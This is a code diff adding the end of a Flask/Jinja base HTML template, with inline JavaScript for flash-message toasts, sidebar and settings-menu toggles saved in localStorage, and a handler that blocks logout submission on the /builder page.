+    {% with messages = get_flashed_messages(with_categories=true) %}
+    {% if messages %}
+    <script>
+    (function () {
+      function run() {
+        if (window.PanelToast) PanelToast.boot({{ messages|tojson }});
+      }
+      if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', run);
+      else run();
+    })();
+    </script>
+    {% endif %}
+    {% endwith %}
+    <script>
+        (function () {
+            var logoutForm = document.querySelector('form[action*="logout"]');
+            if (logoutForm) {
+                logoutForm.addEventListener('submit', function(e) {
+                    if (window.location.pathname === '/builder') {
+                        e.preventDefault();
+                        return false;
+                    }
+                });
+            }
+            var sidebar = document.getElementById('sidebar');
+            var toggle = document.getElementById('sidebarToggle');
+            var scrim = document.getElementById('sidebarScrim');
+            function closeNav() {
+                sidebar.classList.remove('open');
+                scrim.classList.remove('show');
+                scrim.hidden = true;
+            }
+            function openNav() {
+                sidebar.classList.add('open');
+                scrim.hidden = false;
+                scrim.classList.add('show');
+            }
+            if (toggle) toggle.addEventListener('click', function () {
+                if (sidebar.classList.contains('open')) closeNav();
+                else openNav();
+            });
+            if (scrim) scrim.addEventListener('click', closeNav);
+
+            var settingsGroup = document.getElementById('settingsNavGroup');
+            var settingsToggle = document.getElementById('settingsNavToggle');
+            if (settingsGroup && settingsToggle) {
+                function syncSettingsNav(open) {
+                    settingsGroup.classList.toggle('is-open', open);
+                    settingsToggle.setAttribute('aria-expanded', open ? 'true' : 'false');
+                    try { localStorage.setItem('settings-nav-open', open ? '1' : '0'); } catch (err) {}
+                }
+
+                if (!settingsGroup.classList.contains('is-open')) {
+                    try {
+                        if (localStorage.getItem('settings-nav-open') === '1') {
+                            syncSettingsNav(true);
+                        }
+                    } catch (err) {}
+                }
+
+                settingsToggle.addEventListener('click', function () {
+                    syncSettingsNav(!settingsGroup.classList.contains('is-open'));
+                });
+            }
+
+            document.addEventListener('mouseup', function(e) {
+                var btn = e.target.closest('button, .btn, a.btn');
+                if (btn) btn.blur();
+            });
+        })();
+    </script>
+    {% block extra_js %}{% endblock %}
+</body>
+</html>
+
